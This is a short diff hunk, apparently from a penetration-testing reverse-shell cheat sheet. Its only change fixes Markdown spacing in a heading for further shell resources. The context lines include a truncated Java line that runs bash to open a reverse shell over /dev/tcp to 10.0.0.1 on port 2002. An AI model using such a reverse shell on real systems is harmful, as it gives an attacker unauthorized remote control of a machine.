@@ -163,7 +163,7 @@ p = r.exec(["/bin/bash","-c","exec 5<>/dev/tcp/10.0.0.1/2002;cat <&5 | while rea
 p.waitFor()
 ```
 
-*Other shell resources
+* Other shell resources
 ```
 pentest monkey
 python-pty-shells
